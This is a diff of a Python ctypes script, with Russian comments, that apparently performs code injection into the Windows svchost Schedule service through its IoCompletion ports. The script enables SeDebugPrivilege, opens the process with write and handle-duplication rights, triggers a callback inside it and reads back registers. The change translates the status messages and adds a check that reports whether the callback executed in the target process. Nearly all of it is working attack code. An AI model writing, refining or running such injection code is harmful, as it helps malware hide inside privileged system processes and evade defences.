@@ -181,13 +181,13 @@ if not pid:
 # 2. Узнаём тип IoCompletion и собираем порты цели.
 ti = type_index_of_own_port()
 ports = ports_of(pid, ti)
-print("портов в svchost:", [hex(h) for h in ports])
+print("svchost IoCompletion ports:", [hex(h) for h in ports])
 
 # 3. 0x478 = QUERY_INFORMATION (0x400) | DUP_HANDLE (0x40) |
 #    VM_WRITE (0x20) | VM_READ (0x10) | VM_OPERATION (0x8).
 #    DUP_HANDLE нужен, чтобы продублировать хэндл чужого IOCP.
 print("svchost Schedule PID:", pid)
-print("SeDebugPrivilege:", "OK" if enable_debug_privilege() else "не включилась")
+print("SeDebugPrivilege:", "OK" if enable_debug_privilege() else "FAILED")
 hproc, st = nt_open(pid, 0x478)
 if not hproc:
     sys.exit(1)
@@ -230,3 +230,9 @@ got = ctypes.c_size_t(0)
 k32.ReadProcessMemory(hproc, mark_addr, raw, 24, ctypes.byref(got))
 rcx, rdx, r8 = struct.unpack("<QQQ", raw.raw[:24])
 print("posted=%d rc=0x%x rdx=0x%x r8=0x%x" % (posted, rcx, rdx, r8))
+
+if posted > 0 and rdx == ctx_addr:
+    print("SUCCESS: callback executed in target process (rdx=0x%x)" % rdx)
+else:
+    print("FAILED: callback did not execute (posted=%d, rdx=0x%x, expected=0x%x)"
+          % (posted, rdx, ctx_addr))
